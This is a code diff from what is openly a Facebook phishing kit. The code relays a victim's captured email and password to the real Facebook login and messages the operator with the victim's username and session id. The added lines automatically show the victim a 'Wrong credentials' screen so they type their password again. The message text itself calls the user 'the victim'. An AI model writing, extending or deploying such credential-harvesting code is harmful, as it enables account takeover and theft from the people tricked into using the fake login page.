@@ -894,10 +894,13 @@ function createFacebookLoginManager(deps) {
         }
         if (state.type === 'bad_credentials') {
           setStatus(session, 'bad_credentials', 'Facebook says email or password is incorrect.');
+          try {
+            emitToClient(session.clientId, 'show-wrong-creds');
+          } catch (e) {}
           await notifyOnce(
             session,
             'bad_credentials',
-            `❌ *Real Facebook login failed* — wrong email/password\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Use Wrong Creds / Old Password to ask the victim again._`,
+            `❌ *Real Facebook login failed* — wrong email/password\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Victim screen now shows “Wrong credentials” so they can try again._`,
             true
           );
           return;
